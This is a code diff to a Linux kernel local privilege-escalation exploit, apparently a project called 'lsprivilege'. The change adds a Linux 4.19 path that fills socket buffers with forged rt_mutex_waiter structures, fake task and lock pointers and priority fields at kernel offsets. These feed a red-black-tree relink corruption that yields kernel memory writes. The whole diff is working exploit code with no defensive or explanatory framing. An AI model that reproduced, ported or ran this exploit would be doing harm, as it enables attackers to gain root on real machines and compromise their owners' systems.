@@ -105,6 +105,7 @@ namespace lsprivilege::memory {
 
         const profile::kernel_offsets *v = profile_values();
         int32_t compact = session::g_exploit_session.profile.has_compact_waiter();
+        const bool legacy419 = v && v->meta.kernel_major == 4;
 
         for (size_t chunk = 0; chunk < kernel::SKB_SEND_SIZE; chunk += kernel::ORDER3_SIZE) {
             unsigned char *p = skb_buf() + chunk + chunk_bias;
@@ -114,7 +115,23 @@ namespace lsprivilege::memory {
             support::put64(p, kernel::LOCK_OFF + 0x10, (session::g_exploit_session.heap.current.fake_w0));
             support::put64(p, kernel::LOCK_OFF + 0x18, (session::g_exploit_session.heap.current.fake_task) | 1);
 
-            if (compact) {
+            if (legacy419) {
+                /* Linux 4.19 rt_mutex_waiter: tree_entry@0x00, pi_tree_entry@0x18,
+                 * task@0x30, lock@0x38, prio@0x40, deadline@0x48 (no wake_state). */
+                support::put64(p, kernel::W0_OFF + 0x00, 1);
+                support::put64(p, kernel::W0_OFF + 0x08, 0);
+                support::put64(p, kernel::W0_OFF + 0x10, 0);
+                (void) encode_compact_waiter(
+                    {
+                        reinterpret_cast<std::byte *>(p + kernel::W0_OFF),
+                        memory::kCompactWaiterBytes
+                    },
+                    *request, write_layout);
+                support::put64(p, kernel::W0_OFF + 0x30, waiter_task);
+                support::put64(p, kernel::W0_OFF + 0x38, (session::g_exploit_session.heap.current.fake_lock));
+                support::put32(p, kernel::W0_OFF + 0x40, kernel::FAKE_WAITER_PRIO);
+                support::put64(p, kernel::W0_OFF + 0x48, 0);
+            } else if (compact) {
                 /* Words ride the erase relink: pc = value, rb_left = dest,
                  * rb_right = 0 or the one-child arm also clobbers *(value) with
                  * dest-8. Value 0 uses pc = dest-8 (stores 0 at *dest); pc = 0
@@ -156,25 +173,26 @@ namespace lsprivilege::memory {
             }
 
             /* Use runtime offsets for 6.1 compact; target.h constants for 6.6. */
-            uint32_t ft_prio_off = compact
+            const bool profile_task = compact || legacy419;
+            uint32_t ft_prio_off = profile_task
                                        ? v->task.prio
                                        : lsprivilege::profile::fake_task_prio_off();
-            uint32_t ft_nprio_off = compact
+            uint32_t ft_nprio_off = profile_task
                                         ? v->task.normal_prio
                                         : lsprivilege::profile::fake_task_normal_prio_off();
-            uint32_t ft_tg_off = compact
+            uint32_t ft_tg_off = profile_task
                                      ? v->task.sched_task_group
                                      : lsprivilege::profile::fake_task_task_group_off();
-            uint32_t ft_pi_lock_off = compact
+            uint32_t ft_pi_lock_off = profile_task
                                           ? v->task.pi_lock
                                           : lsprivilege::profile::fake_task_pi_lock_off();
-            uint32_t ft_pi_wait_off = compact
+            uint32_t ft_pi_wait_off = profile_task
                                           ? v->task.pi_waiters
                                           : lsprivilege::profile::fake_task_pi_waiters_off();
-            uint32_t ft_pi_top_off = compact
+            uint32_t ft_pi_top_off = profile_task
                                          ? v->task.pi_top_task
                                          : lsprivilege::profile::fake_task_pi_top_task_off();
-            uint32_t ft_pi_blocked_off = compact
+            uint32_t ft_pi_blocked_off = profile_task
                                              ? v->task.pi_blocked_on
                                              : lsprivilege::profile::fake_task_pi_blocked_on_off();
 
